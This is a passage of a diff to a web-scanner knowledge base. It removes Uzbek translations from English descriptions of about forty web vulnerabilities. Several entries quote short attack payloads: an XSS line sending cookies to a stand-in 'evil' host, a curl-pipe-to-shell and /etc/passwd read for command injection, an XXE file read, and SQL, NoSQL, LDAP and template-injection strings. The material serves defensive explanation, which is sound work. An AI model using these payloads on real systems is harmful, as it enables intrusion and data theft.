@@ -11,9 +11,8 @@ window.KB_ENTRIES = [
   {
     slug: 'missing-csp',
     severity: 'medium',
-    title: { uz: 'Content-Security-Policy (CSP) yo‘q', en: 'Missing Content-Security-Policy' },
+    title: { en: 'Missing Content-Security-Policy' },
     attack: {
-      uz: 'CSP bo‘lmasa, sahifaga qandaydir yo‘l bilan script tushsa, brauzer uni ishonchli kodday bajaradi. Xaker izoh maydoni, URL parametri yoki buzilgan CDN orqali <script> kiritadi → foydalanuvchining sessiya cookie’si o‘g‘irlanadi, forma ma’lumotlari yashirin saytga yuboriladi. CSP aynan shu “kutilmagan script”ni bloklaydi.',
       en: 'Without CSP, any script that reaches the page - through a comment field, a URL parameter or a compromised CDN - runs with full trust. The attacker steals the session cookie or exfiltrates form data. CSP blocks exactly that unexpected script.'
     },
     fix: [
@@ -28,9 +27,8 @@ window.KB_ENTRIES = [
   {
     slug: 'missing-hsts',
     severity: 'medium',
-    title: { uz: 'Strict-Transport-Security (HSTS) yo‘q', en: 'Missing Strict-Transport-Security' },
+    title: { en: 'Missing Strict-Transport-Security' },
     attack: {
-      uz: 'Birinchi tashrif http orqali bo‘lsa, xaker Wi-Fi yoki DNS darajasida javobni o‘zgartirib, foydalanuvchini soxta http sahifasiga tushirishi mumkin (SSL-strip). HSTS brauzerga “bu domenga faqat https bilan kir” deb aytadi va bu hujumni to‘xtatadi.',
       en: 'On the first http visit an attacker on the network can rewrite the response and downgrade the user to a fake http page (SSL stripping). HSTS tells the browser to use https only for this domain, which closes that window.'
     },
     fix: [
@@ -45,9 +43,8 @@ window.KB_ENTRIES = [
   {
     slug: 'clickjacking',
     severity: 'medium',
-    title: { uz: 'Clickjacking (X-Frame-Options / frame-ancestors yo‘q)', en: 'Clickjacking (missing X-Frame-Options)' },
+    title: { en: 'Clickjacking (missing X-Frame-Options)' },
     attack: {
-      uz: 'Xaker sizning saytingizni ko‘rinmas iframe ichida ochib, ustiga “Sovg‘a olish” tugmasini chizadi. Foydalanuvchi ko‘rgan tugmani bosadi, aslida esa ostidagi “Parolni o‘zgartirish” yoki “To‘lovni tasdiqlash” tugmasi bosiladi.',
       en: 'The attacker frames your site invisibly and draws a decoy button on top. The user clicks the decoy, but the click lands on the real "change password" or "confirm payment" control underneath.'
     },
     fix: [
@@ -62,9 +59,8 @@ window.KB_ENTRIES = [
   {
     slug: 'weak-tls',
     severity: 'high',
-    title: { uz: 'Zaif TLS versiyasi yoki shifrlar', en: 'Weak TLS versions or ciphers' },
+    title: { en: 'Weak TLS versions or ciphers' },
     attack: {
-      uz: 'TLS 1.0/1.1, RC4, 3DES yoki eksport shifrlari ma’lum hujumlarga ochiq (BEAST, POODLE, Sweet32). Tarmoqdagi xaker shifrlangan trafikni ushlab, uni ochishga urinadi yoki downgrade qilib ochiq matnga tushiradi. Sertifikat muddati o‘tgan bo‘lsa, brauzer ogohlantiradi, lekin ilova davom etishi mumkin.',
       en: 'TLS 1.0/1.1, RC4, 3DES and export ciphers are exposed to known attacks (BEAST, POODLE, Sweet32). An on-path attacker records the traffic and tries to decrypt or downgrade it. An expired certificate only warns the browser; apps may keep going.'
     },
     fix: [
@@ -79,9 +75,8 @@ window.KB_ENTRIES = [
   {
     slug: 'cors',
     severity: 'high',
-    title: { uz: 'CORS noto‘g‘ri sozlangan', en: 'CORS misconfiguration' },
+    title: { en: 'CORS misconfiguration' },
     attack: {
-      uz: 'Server `Access-Control-Allow-Origin: *` yoki `Origin`ni so‘zsiz qaytarsa, xakerning saytidagi script sizning domeningiz API’siga brauzer orqali murojaat qilib, cookie bilan autentifikatsiya qilingan javoblarni o‘qib oladi. `Allow-Credentials: true` bilan bu ayniqsa xavfli.',
       en: 'If the server reflects any Origin (or allows *) together with credentials, a script on the attacker\'s site can call your API through the victim\'s browser and read authenticated responses.'
     },
     fix: [
@@ -96,9 +91,8 @@ window.KB_ENTRIES = [
   {
     slug: 'exposed-env-git',
     severity: 'critical',
-    title: { uz: 'Ochiq .env yoki .git fayllari', en: 'Exposed .env or .git' },
+    title: { en: 'Exposed .env or .git' },
     attack: {
-      uz: 'Xaker `/.env`, `/.git/config` kabi standart yo‘llarni skanerlaydi. `.env`dan API kalitlar, DB parollari, JWT secret chiqadi; `.git`dan butun manba kod va eski commitlardagi sirlar tiklanadi. Bu to‘g‘ridan-to‘g‘ri tizimni egallashga olib keladi.',
       en: 'The attacker probes well-known paths. .env leaks API keys, database passwords and JWT secrets; .git exposes the whole source history including old secrets. Either can lead to full takeover.'
     },
     fix: [
@@ -113,9 +107,8 @@ window.KB_ENTRIES = [
   {
     slug: 'sql-injection',
     severity: 'critical',
-    title: { uz: 'SQL in’ektsiyasi (SQLi)', en: 'SQL injection' },
+    title: { en: 'SQL injection' },
     attack: {
-      uz: 'Xaker `?id=1\' OR \'1\'=\'1` kabi qiymat yuboradi. Kod bu qiymatni so‘rovga ulasa, xaker butun bazani o‘qiy oladi (`UNION SELECT`), parol hash’larini chiqaradi yoki `DROP TABLE` bilan ma’lumotni o‘chiradi. Ba’zi holatlarda `xp_cmdshell` orqali buyruq ham bajariladi.',
       en: 'The attacker sends a value like ?id=1\' OR \'1\'=\'1. If the code concatenates it into a query, they can read the whole database (UNION SELECT), dump password hashes or destroy data. Some stacks even allow command execution.'
     },
     fix: [
@@ -130,9 +123,8 @@ window.KB_ENTRIES = [
   {
     slug: 'xss',
     severity: 'high',
-    title: { uz: 'Cross-site scripting (XSS)', en: 'Cross-site scripting (XSS)' },
+    title: { en: 'Cross-site scripting (XSS)' },
     attack: {
-      uz: 'Xaker `<img src=x onerror=fetch(\'//evil/\'+document.cookie)>` yuboradi. Sayt uni ekranga chiqarsa, brauzer scriptni bajaradi: session cookie o‘g‘irlanadi, klaviatura bosishlari kuzatiladi, foydalanuvchi nomidan so‘rovlar yuboriladi. Saqlangan XSS bo‘lsa, har bir tashrif buyuruvchiga ta’sir qiladi.',
       en: 'The attacker submits a payload such as <img src=x onerror=...>. If the page renders it as HTML, the browser runs it: cookies are stolen, keystrokes logged, requests sent as the victim. Stored XSS hits every visitor.'
     },
     fix: [
@@ -147,9 +139,8 @@ window.KB_ENTRIES = [
   {
     slug: 'jwt',
     severity: 'high',
-    title: { uz: 'JWT zaifliklari', en: 'JWT weaknesses' },
+    title: { en: 'JWT weaknesses' },
     attack: {
-      uz: 'Xaker `alg:none` qilib imzoni olib tashlaydi, `HS256`ga o‘tib ochiq kalitni HMAC secret sifatida ishlatadi, yoki zaif secretni brute-force qiladi. Natijada token ichidagi `role:admin`ni o‘zgartirib, boshqa foydalanuvchi (yoki admin) sifatida kiradi. Muddati cheklanmagan token abadiy ishlaydi.',
       en: 'The attacker strips the signature (alg:none), switches HS256 to HMAC over the public key, or brute-forces a weak secret, then edits role:admin inside the token and acts as another user. Tokens without expiry live forever.'
     },
     fix: [
@@ -164,9 +155,8 @@ window.KB_ENTRIES = [
   {
     slug: 'open-ports',
     severity: 'high',
-    title: { uz: 'Ochiq portlar va ortiqcha xizmatlar', en: 'Open ports and unnecessary services' },
+    title: { en: 'Open ports and unnecessary services' },
     attack: {
-      uz: 'Xaker port skanerlaydi va ochiq 22, 3306, 6379, 9200, 2375 kabi xizmatlarni topadi. Parolsiz Redis yoki Elasticsearch orqali ma’lumot o‘qiladi, Docker API orqali konteyner egallanadi, eski SSH versiyasi esa zaiflikdan foydalaniladi. Har bir ochiq port hujum maydonini kengaytiradi.',
       en: 'A port scan reveals 22, 3306, 6379, 9200, 2375 and friends. An unauthenticated Redis or Elasticsearch leaks data, the Docker API gives a container shell, an old SSH version is exploited. Every open port widens the attack surface.'
     },
     fix: [
@@ -181,9 +171,8 @@ window.KB_ENTRIES = [
   {
     slug: 'rate-limit',
     severity: 'medium',
-    title: { uz: 'Rate limit yo‘q (DDoS / resurslarni tugatish)', en: 'No rate limiting (DDoS / resource exhaustion)' },
+    title: { en: 'No rate limiting (DDoS / resource exhaustion)' },
     attack: {
-      uz: 'Xaker bitta endpointga sekundiga minglab so‘rov yuboradi (yoki parolni brute-force qiladi). CPU, DB ulanishlari, xotira tugaydi va haqiqiy foydalanuvchilar uchun sayt yotadi. Login endpointida rate limit bo‘lmasa, parollar ham cheksiz sinab ko‘riladi.',
       en: 'The attacker floods one endpoint (or brute-forces a login). CPU, database connections and memory run out and the site goes down for real users. Without a login limit, passwords are also guessed without bound.'
     },
     fix: [
@@ -198,9 +187,8 @@ window.KB_ENTRIES = [
   {
     slug: 'broken-access-control',
     severity: 'high',
-    title: { uz: 'Buzilgan ruxsat nazorati (IDOR)', en: 'Broken access control (IDOR)' },
+    title: { en: 'Broken access control (IDOR)' },
     attack: {
-      uz: 'Foydalanuvchi URL yoki so‘rovdagi ID’ni o‘zgartirib (masalan /invoice/1001 → /invoice/1002) boshqa odamning ma’lumotini ochadi. Server “bu obyekt shu foydalanuvchiga tegishlimi?” deb tekshirmasa, autentifikatsiya ham yordam bermaydi.',
       en: 'Changing an id in the URL or request body (/invoice/1001 → /invoice/1002) lets a user open someone else’s data. If the server never asks “does this object belong to this user?”, authentication alone does not help.'
     },
     fix: [
@@ -213,9 +201,8 @@ window.KB_ENTRIES = [
   {
     slug: 'csrf',
     severity: 'high',
-    title: { uz: 'CSRF (Cross-Site Request Forgery)', en: 'CSRF (Cross-Site Request Forgery)' },
+    title: { en: 'CSRF (Cross-Site Request Forgery)' },
     attack: {
-      uz: 'Foydalanuvchi saytga kirgan holatda xaker boshqa saytda yashirin forma yoki rasmni ochadi va brauzer foydalanuvchining cookie’si bilan pul o‘tkazish, parolni almashtirish yoki emailni o‘zgartirish so‘rovini avtomatik yuboradi. Foydalanuvchi hech narsa bosmasa ham amal bajariladi.',
       en: 'While the user is signed in, the attacker opens a hidden form or image on another site and the browser sends a state-changing request (transfer, password change, email change) with the user’s cookie. The action happens even though the user clicked nothing.'
     },
     fix: [
@@ -228,9 +215,8 @@ window.KB_ENTRIES = [
   {
     slug: 'ssrf',
     severity: 'high',
-    title: { uz: 'SSRF (Server-Side Request Forgery)', en: 'SSRF (Server-Side Request Forgery)' },
+    title: { en: 'SSRF (Server-Side Request Forgery)' },
     attack: {
-      uz: 'Xaker serverga “bu URL’ni yuklab ber” deydi va serverga http://127.0.0.1/admin yoki http://169.254.169.254 (bulut metadata, tokenlar) kabi ichki manzillarni ochirtiradi. Firewall tashqaridan yopiq bo‘lsa ham, so‘rov serverning ichidan ketadi.',
       en: 'The attacker makes the server fetch a URL they choose: http://127.0.0.1/admin or http://169.254.169.254 (cloud metadata with credentials). Even when the firewall blocks the outside, the request leaves from inside the server.'
     },
     fix: [
@@ -242,9 +228,8 @@ window.KB_ENTRIES = [
   {
     slug: 'xxe',
     severity: 'high',
-    title: { uz: 'XXE (XML External Entity)', en: 'XXE (XML External Entity)' },
+    title: { en: 'XXE (XML External Entity)' },
     attack: {
-      uz: 'XML parser tashqi entity’larni ochsa, xaker DOCTYPE ichida fayl tizimidan fayl yoki ichki URL o‘qib javobga chiqaradi: <!ENTITY xxe SYSTEM "file:///etc/passwd">. Ba’zi hollarda bu SSRF yoki “billion laughs” DoS’ga ham aylanadi.',
       en: 'When the XML parser resolves external entities, a DOCTYPE such as <!ENTITY xxe SYSTEM "file:///etc/passwd"> reads local files or internal URLs into the response. It can escalate to SSRF or a billion-laughs DoS.'
     },
     fix: [
@@ -257,9 +242,8 @@ window.KB_ENTRIES = [
   {
     slug: 'command-injection',
     severity: 'critical',
-    title: { uz: 'Buyruq inyeksiyasi (OS command injection)', en: 'OS command injection' },
+    title: { en: 'OS command injection' },
     attack: {
-      uz: 'Kiritilgan qiymat shell buyrug‘iga qo‘shilsa, xaker ; cat /etc/passwd yoki $(curl attacker.sh|sh) orqali serverda ixtiyoriy buyruq bajaradi. Bu odatda to‘liq server egallashga olib boradi.',
       en: 'When user input is concatenated into a shell command, the attacker runs anything on the server with ; cat /etc/passwd or $(curl attacker.sh|sh). This usually means full server compromise.'
     },
     fix: [
@@ -272,9 +256,8 @@ window.KB_ENTRIES = [
   {
     slug: 'path-traversal',
     severity: 'high',
-    title: { uz: 'Yo‘l traversali (Path traversal)', en: 'Path traversal' },
+    title: { en: 'Path traversal' },
     attack: {
-      uz: 'Fayl nomidagi ../../ orqali xaker veb ildizidan chiqib ixtiyoriy faylni o‘qiydi: ?file=../../../../etc/passwd. Tashqi fayl yuklash bo‘lsa, bu yozishga aylanib RCE’ga olib borishi mumkin.',
       en: 'Through ../ in a file name the attacker escapes the web root and reads arbitrary files: ?file=../../../../etc/passwd. With an upload it can become a write and then code execution.'
     },
     fix: [
@@ -287,9 +270,8 @@ window.KB_ENTRIES = [
   {
     slug: 'file-upload',
     severity: 'high',
-    title: { uz: 'Cheklanmagan fayl yuklash', en: 'Unrestricted file upload' },
+    title: { en: 'Unrestricted file upload' },
     attack: {
-      uz: 'Server yuklangan faylning turini va nomini tekshirmasa, xaker .php yoki .jsp yuklab, keyin uni ochib serverda kod bajaradi. Original nomdagi ../ orqali faylni boshqa joyga ham yozish mumkin.',
       en: 'If the server trusts the uploaded file’s type and name, the attacker uploads a .php or .jsp, opens it, and executes code on the server. A ../ in the original name can also write outside the upload directory.'
     },
     fix: [
@@ -301,9 +283,8 @@ window.KB_ENTRIES = [
   {
     slug: 'ssti',
     severity: 'critical',
-    title: { uz: 'Server-side template injection (SSTI)', en: 'Server-side template injection (SSTI)' },
+    title: { en: 'Server-side template injection (SSTI)' },
     attack: {
-      uz: 'Foydalanuvchi matni shablon sifatida bajarilsa, {{7*7}} → 49 bo‘lishi bilan bu tasdiqlanadi, keyin {{config}} yoki Python’da {{\'\'.__class__.__mro__...}} orqali serverdagi ma’lumot va kodga yetish mumkin. Ko‘pincha RCE bilan tugaydi.',
       en: 'If user text is compiled as a template, {{7*7}} → 49 confirms it; then {{config}} or, in Python, {{\'\'.__class__.__mro__...}} reaches server data and code. It often ends in RCE.'
     },
     fix: [
@@ -316,9 +297,8 @@ window.KB_ENTRIES = [
   {
     slug: 'nosql-injection',
     severity: 'high',
-    title: { uz: 'NoSQL inyeksiyasi', en: 'NoSQL injection' },
+    title: { en: 'NoSQL injection' },
     attack: {
-      uz: 'JSON tanasi to‘g‘ridan-to‘g‘ri Mongo so‘roviga tushsa, xaker {"password":{"$ne":null}} yuborib login tekshiruvini chetlab o‘tadi yoki $where bilan server tomonda ifoda bajaradi.',
       en: 'If a JSON body flows straight into a Mongo query, {"password":{"$ne":null}} bypasses the login check, and $where can execute an expression on the server.'
     },
     fix: [
@@ -330,9 +310,8 @@ window.KB_ENTRIES = [
   {
     slug: 'ldap-injection',
     severity: 'high',
-    title: { uz: 'LDAP inyeksiyasi', en: 'LDAP injection' },
+    title: { en: 'LDAP injection' },
     attack: {
-      uz: 'Filtrga kiritilgan qiymat escape qilinmasa, xaker *)(uid=*))(|(uid=* kabi payload bilan filtr mantiqini o‘zgartirib, autentifikatsiyani chetlab o‘tadi yoki katalogdan ortiqcha yozuvlarni oladi.',
       en: 'Unescaped input in a filter lets *)(uid=*))(|(uid=* change the filter logic, bypassing authentication or returning far more directory entries than intended.'
     },
     fix: [
@@ -345,9 +324,8 @@ window.KB_ENTRIES = [
   {
     slug: 'xpath-injection',
     severity: 'high',
-    title: { uz: 'XPath inyeksiyasi', en: 'XPath injection' },
+    title: { en: 'XPath injection' },
     attack: {
-      uz: 'Foydalanuvchi qiymati XPath ifodasiga to‘g‘ridan-to‘g‘ri qo‘shilsa, xaker \' or \'1\'=\'1 kabi payload bilan shartni doim rost qilib autentifikatsiyani chetlab o‘tadi yoki XML hujjatning boshqa tugunlarini (masalan, parol hash‘larini) o‘qiydi.',
       en: 'When input is concatenated into an XPath expression, \' or \'1\'=\'1 makes the condition always true - bypassing authentication or reading other nodes of the XML document (such as password hashes).'
     },
     fix: [
@@ -360,9 +338,8 @@ window.KB_ENTRIES = [
   {
     slug: 'session-management',
     severity: 'high',
-    title: { uz: 'Sessiya boshqaruvidagi xatolar', en: 'Session management flaws' },
+    title: { en: 'Session management flaws' },
     attack: {
-      uz: 'Login’dan keyin sessiya ID yangilanmasa (session fixation), xaker oldindan bergan ID bilan foydalanuvchi sessiyasini egallaydi. Uzoq muddatli, chiqishda bekor qilinmaydigan tokenlar ham o‘g‘irlanganda abadiy ishlaydi.',
       en: 'If the session id is not rotated at login (session fixation), the attacker’s pre-set id becomes the victim’s session. Long-lived tokens that are not revoked on logout keep working forever once stolen.'
     },
     fix: [
@@ -375,9 +352,8 @@ window.KB_ENTRIES = [
   {
     slug: 'cookie-flags',
     severity: 'medium',
-    title: { uz: 'Cookie flag’lari yo‘q (HttpOnly / Secure / SameSite)', en: 'Missing cookie flags (HttpOnly / Secure / SameSite)' },
+    title: { en: 'Missing cookie flags (HttpOnly / Secure / SameSite)' },
     attack: {
-      uz: 'HttpOnly bo‘lmasa XSS orqali sessiya cookie’si o‘qiladi; Secure bo‘lmasa u HTTP orqali ham ketib, Wi-Fi tinglovchisiga tushadi; SameSite bo‘lmasa CSRF osonlashadi. Bitta zaiflik boshqalarini kuchaytiradi.',
       en: 'Without HttpOnly an XSS reads the session cookie; without Secure it also travels over HTTP and leaks to a network listener; without SameSite CSRF gets easier. One missing flag amplifies the others.'
     },
     fix: [
@@ -390,9 +366,8 @@ window.KB_ENTRIES = [
   {
     slug: 'directory-listing',
     severity: 'low',
-    title: { uz: 'Katalog ro‘yxati ochiq (directory listing)', en: 'Directory listing enabled' },
+    title: { en: 'Directory listing enabled' },
     attack: {
-      uz: 'Server papka ichini ro‘yxat qilib bersa, xaker zaxira fayllar, eski skriptlar, yuklangan hujjatlarni ko‘rib chiqadi va keyingi hujum uchun nishon topadi. O‘z-o‘zidan buzilish emas, lekin ma’lumot sizib chiqishini osonlashtiradi.',
       en: 'When the server lists a directory, the attacker browses backups, old scripts and uploaded documents and finds the next target. Not a break by itself, but it makes disclosure easy.'
     },
     fix: [
@@ -405,9 +380,8 @@ window.KB_ENTRIES = [
   {
     slug: 'information-disclosure',
     severity: 'low',
-    title: { uz: 'Ma’lumot sizib chiqishi (banner, stack trace)', en: 'Information disclosure (banners, stack traces)' },
+    title: { en: 'Information disclosure (banners, stack traces)' },
     attack: {
-      uz: 'Javob sarlavhalari va xato sahifalari server versiyasi, framework, fayl yo‘llari va ba’zan SQL so‘rovini ko‘rsatadi. Xaker aynan shu versiyadagi ma’lum CVE’ni tanlaydi.',
       en: 'Response headers and error pages reveal server versions, frameworks, file paths and sometimes SQL. The attacker picks the exact CVE that matches the version.'
     },
     fix: [
@@ -420,9 +394,8 @@ window.KB_ENTRIES = [
   {
     slug: 'debug-mode',
     severity: 'medium',
-    title: { uz: 'Debug rejimi ochiq', en: 'Debug mode exposed' },
+    title: { en: 'Debug mode exposed' },
     attack: {
-      uz: 'DEBUG=true bo‘lsa, xato sahifasi kod, konfiguratsiya, cookie va ba’zan muhit o‘zgaruvchilarini ko‘rsatadi; /debug/pprof yoki /actuator esa profil, heap va goroutine’larni ochadi. Bu ma’lumot hujumga to‘g‘ridan-to‘g‘ri ko‘maklashadi.',
       en: 'With DEBUG=true an error page shows code, settings, cookies and sometimes environment variables; /debug/pprof or /actuator exposes profiles, heap and goroutines. That information directly aids an attack.'
     },
     fix: [
@@ -435,9 +408,8 @@ window.KB_ENTRIES = [
   {
     slug: 'exposed-admin-panel',
     severity: 'high',
-    title: { uz: 'Ochiq admin panel', en: 'Exposed admin panel' },
+    title: { en: 'Exposed admin panel' },
     attack: {
-      uz: 'phpMyAdmin, /admin, /actuator yoki Jenkins paneli internetga ochiq bo‘lsa, xaker parolni brute-force qiladi yoki eski versiyadagi CVE’ni qo‘llaydi. Panel egallansa, butun tizim egallanadi.',
       en: 'A phpMyAdmin, /admin, /actuator or Jenkins panel reachable from the internet invites password brute force or an old-version CVE. Whoever owns the panel owns the system.'
     },
     fix: [
@@ -450,9 +422,8 @@ window.KB_ENTRIES = [
   {
     slug: 'default-credentials',
     severity: 'critical',
-    title: { uz: 'Standart parollar', en: 'Default credentials' },
+    title: { en: 'Default credentials' },
     attack: {
-      uz: 'admin/admin, root/root kabi zavod parollari o‘zgarmasa, xaker birinchi urinishda kiradi. Bu router, panel, database va IoT qurilmalarida eng keng tarqalgan sabab.',
       en: 'Unchanged factory passwords like admin/admin or root/root let the attacker in on the first try. It is the most common way into routers, panels, databases and IoT devices.'
     },
     fix: [
@@ -464,9 +435,8 @@ window.KB_ENTRIES = [
   {
     slug: 'dns-zone-transfer',
     severity: 'medium',
-    title: { uz: 'DNS zona transferi ochiq (AXFR)', en: 'DNS zone transfer allowed (AXFR)' },
+    title: { en: 'DNS zone transfer allowed (AXFR)' },
     attack: {
-      uz: 'Nameserver AXFR’ga ruxsat bersa, xaker butun zonani — barcha subdomenlar, ichki hostlar, email va VPN manzillarini — bitta so‘rovda yuklab oladi. Bu keyingi hujumlar uchun xarita beradi.',
       en: 'If the nameserver answers AXFR, the attacker downloads the whole zone in one request: every subdomain, internal host, mail and VPN address. It is a map for the next attack.'
     },
     fix: [
@@ -478,9 +448,8 @@ window.KB_ENTRIES = [
   {
     slug: 'subdomain-takeover',
     severity: 'high',
-    title: { uz: 'Subdomain takeover (dangling DNS)', en: 'Subdomain takeover (dangling DNS)' },
+    title: { en: 'Subdomain takeover (dangling DNS)' },
     attack: {
-      uz: 'Subdomen CNAME’si endi mavjud bo‘lmagan xizmatga (herokudns.com, github.io, s3 bucket) ishora qilsa, xaker o‘sha nomni o‘ziga band qilib, sizning domeningiz ostida o‘z sahifasini ochadi. Cookie, email va ishonch o‘g‘irlanadi.',
       en: 'When a subdomain’s CNAME points at a service no longer claimed (herokudns.com, github.io, an S3 bucket), the attacker claims that name and serves their page under your domain. Cookies, email and trust are stolen.'
     },
     fix: [
@@ -493,9 +462,8 @@ window.KB_ENTRIES = [
   {
     slug: 'security-headers',
     severity: 'low',
-    title: { uz: 'Qo‘shimcha xavfsizlik sarlavhalari yo‘q', en: 'Missing security headers' },
+    title: { en: 'Missing security headers' },
     attack: {
-      uz: 'X-Content-Type-Options: nosniff bo‘lmasa brauzer faylni MIME turini “taxmin qilib” boshqacha bajaradi (masalan yuklangan rasmni HTML/JS sifatida). Referrer-Policy yo‘qligi tokenli URL’larni tashqi saytlarga sizdiradi, Permissions-Policy esa kamera/mikrofon kabi API’larni ochiq qoldiradi.',
       en: 'Without X-Content-Type-Options: nosniff the browser sniffs a file’s MIME type and may run an uploaded image as HTML/JS. Without Referrer-Policy, token-bearing URLs leak to external sites; without Permissions-Policy, camera/microphone APIs stay available.'
     },
     fix: [
@@ -508,9 +476,8 @@ window.KB_ENTRIES = [
   {
     slug: 'missing-sri',
     severity: 'low',
-    title: { uz: 'Subresource Integrity (SRI) yo‘q', en: 'Missing Subresource Integrity' },
+    title: { en: 'Missing Subresource Integrity' },
     attack: {
-      uz: 'CDN’dan kelgan script buzilsa (yoki CDN egallansa), brauzer uni sizning sahifangizda ishonchli kodday bajaradi. SRI hash esa fayl o‘zgargan zahoti bloklaydi.',
       en: 'If a CDN-hosted script is compromised (or the CDN is taken over), the browser runs it with your page’s trust. An SRI hash blocks it the moment the file changes.'
     },
     fix: [
@@ -523,9 +490,8 @@ window.KB_ENTRIES = [
   {
     slug: 'mixed-content',
     severity: 'medium',
-    title: { uz: 'Aralash kontent (mixed content)', en: 'Mixed content' },
+    title: { en: 'Mixed content' },
     attack: {
-      uz: 'HTTPS sahifa ichida HTTP’dan yuklanadigan script, rasm yoki iframe bo‘lsa, brauzer qulfni ko‘rsatadi, lekin o‘sha resurs shifrlanmagan ketadi va MITM orqali o‘zgartirilishi mumkin. Script bo‘lsa, butun sahifa xavfsizligi tushadi.',
       en: 'When an HTTPS page loads a script, image or iframe over HTTP, the browser shows a padlock but that resource travels unencrypted and can be modified by a MITM. For scripts, the whole page’s security drops.'
     },
     fix: [
@@ -538,9 +504,8 @@ window.KB_ENTRIES = [
   {
     slug: 'http-methods',
     severity: 'low',
-    title: { uz: 'Xavfli HTTP metodlari ochiq (TRACE, PUT, DELETE)', en: 'Dangerous HTTP methods enabled (TRACE, PUT, DELETE)' },
+    title: { en: 'Dangerous HTTP methods enabled (TRACE, PUT, DELETE)' },
     attack: {
-      uz: 'TRACE bo‘lsa, xaker cookie’ni aks ettirib o‘g‘irlay oladi (XST); PUT/DELETE esa fayl yozish yoki o‘chirishga yo‘l beradi. Ko‘p serverlarda bu metodlar faqat statik fayllarga kerak bo‘ladi.',
       en: 'With TRACE the attacker reflects cookies back and steals them (XST); PUT/DELETE allow writing or deleting files. Most servers only need these for static files, if at all.'
     },
     fix: [
@@ -552,9 +517,8 @@ window.KB_ENTRIES = [
   {
     slug: 'request-smuggling',
     severity: 'high',
-    title: { uz: 'HTTP request smuggling', en: 'HTTP request smuggling' },
+    title: { en: 'HTTP request smuggling' },
     attack: {
-      uz: 'Frontend va backend Content-Length/Transfer-Encoding’ni boshqacha talqin qilsa, xaker bitta so‘rovga ikkinchisini “yashirib” yuboradi. Natijada boshqa foydalanuvchilarning so‘rovlari bilan aralashib, keshlarni zaharlash, autentifikatsiyani chetlab o‘tish yoki javoblarni o‘g‘irlash mumkin.',
       en: 'When the frontend and backend interpret Content-Length/Transfer-Encoding differently, the attacker smuggles a second request inside the first. It mixes with other users’ requests, enabling cache poisoning, auth bypass or response theft.'
     },
     fix: [
@@ -567,9 +531,8 @@ window.KB_ENTRIES = [
   {
     slug: 'cache-poisoning',
     severity: 'high',
-    title: { uz: 'Web cache poisoning', en: 'Web cache poisoning' },
+    title: { en: 'Web cache poisoning' },
     attack: {
-      uz: 'Kesh kaliti hisobga olmaydigan sarlavha yoki parametr (X-Forwarded-Host, har xil Host) javobga ta’sir qilsa, xaker bitta so‘rov bilan boshqa hamma foydalanuvchilarga xizmat qiladigan keshga zararli javobni joylaydi.',
       en: 'If a header or parameter outside the cache key (X-Forwarded-Host, Host variants) changes the response, one request lets the attacker plant a malicious response in the cache served to everyone.'
     },
     fix: [
@@ -582,9 +545,8 @@ window.KB_ENTRIES = [
   {
     slug: 'host-header-injection',
     severity: 'medium',
-    title: { uz: 'Host header inyeksiyasi', en: 'Host header injection' },
+    title: { en: 'Host header injection' },
     attack: {
-      uz: 'Host sarlavhasi parol tiklash havolasi yoki redirect manzilida ishlatilsa, xaker Host: evil.com yuborib, foydalanuvchiga yuboriladigan havolani o‘z saytiga qaratadi va tokenni oladi.',
       en: 'When the Host header feeds a password-reset link or a redirect, the attacker sends Host: evil.com and the link mailed to the user points at their site, leaking the token.'
     },
     fix: [
@@ -597,9 +559,8 @@ window.KB_ENTRIES = [
   {
     slug: 'websocket-insecure',
     severity: 'medium',
-    title: { uz: 'Xavfsiz bo‘lmagan WebSocket', en: 'Insecure WebSocket' },
+    title: { en: 'Insecure WebSocket' },
     attack: {
-      uz: 'ws:// (shifrsiz), Origin tekshiruvisiz yoki autentifikatsiyasiz WebSocket bo‘lsa, xaker boshqa saytdan ulanish ochib (cross-site WebSocket hijacking) foydalanuvchi cookie’si bilan ma’lumot oladi, yoki tarmoqda trafikni o‘qib o‘zgartirati.',
       en: 'A ws:// (unencrypted), Origin-unchecked or unauthenticated WebSocket lets another site open a connection with the user’s cookie (cross-site WebSocket hijacking) or lets a network attacker read and modify traffic.'
     },
     fix: [
@@ -612,9 +573,8 @@ window.KB_ENTRIES = [
   {
     slug: 'graphql-introspection',
     severity: 'low',
-    title: { uz: 'GraphQL introspection ochiq', en: 'GraphQL introspection enabled' },
+    title: { en: 'GraphQL introspection enabled' },
     attack: {
-      uz: 'Introspection o‘chiq bo‘lmasa, xaker butun schema’ni — barcha query, mutation va maydonlarni — bitta so‘rovda olib, hujjatlashtirilmagan (lekin mavjud) admin mutation’larini topadi.',
       en: 'With introspection open, the attacker downloads the whole schema, every query, mutation and field, and discovers undocumented (but existing) admin mutations in one request.'
     },
     fix: [
@@ -627,9 +587,8 @@ window.KB_ENTRIES = [
   {
     slug: 'email-spoofing',
     severity: 'medium',
-    title: { uz: 'Email spoofing (SPF/DKIM/DMARC yo‘q)', en: 'Email spoofing (missing SPF/DKIM/DMARC)' },
+    title: { en: 'Email spoofing (missing SPF/DKIM/DMARC)' },
     attack: {
-      uz: 'Domeningiz nomidan soxta xat yuborish mumkin bo‘lsa, xaker mijozlaringizga yoki xodimlarga phishing yuboradi: “parolni tiklash” havolasi sizning domeningizdan kelgandek ko‘rinadi. Bu ishonchni va akkauntlarni o‘g‘irlaydi.',
       en: 'If mail can be sent as your domain, the attacker phishes your customers or staff: a “reset password” link appears to come from you. It steals trust and accounts.'
     },
     fix: [
@@ -642,9 +601,8 @@ window.KB_ENTRIES = [
   {
     slug: 'vulnerable-components',
     severity: 'high',
-    title: { uz: 'Eskirgan, zaif komponentlar', en: 'Vulnerable and outdated components' },
+    title: { en: 'Vulnerable and outdated components' },
     attack: {
-      uz: 'JWT kutubxonasi, jQuery, Log4j yoki eskirgan framework ichida ma’lum CVE bo‘lsa, xaker versiyani aniqlab, tayyor exploitni qo‘llaydi. Ko‘pincha bu bir qatorlik payload bilan RCE’ga olib boradi.',
       en: 'When a JWT library, jQuery, Log4j or an old framework contains a known CVE, the attacker fingerprints the version and runs a ready exploit. It often reaches RCE with a one-line payload.'
     },
     fix: [
@@ -657,9 +615,8 @@ window.KB_ENTRIES = [
   {
     slug: 'insecure-deserialization',
     severity: 'critical',
-    title: { uz: 'Xavfli deserializatsiya', en: 'Insecure deserialization' },
+    title: { en: 'Insecure deserialization' },
     attack: {
-      uz: 'Ishonchsiz ma’lumot pickle.loads, unserialize yoki ObjectInputStream orqali obyektga aylantirilsa, xaker maxsus seriallashtirilgan payload bilan serverda kod bajaradi. Bu odatda to‘liq RCE (masalan gadget chain orqali).',
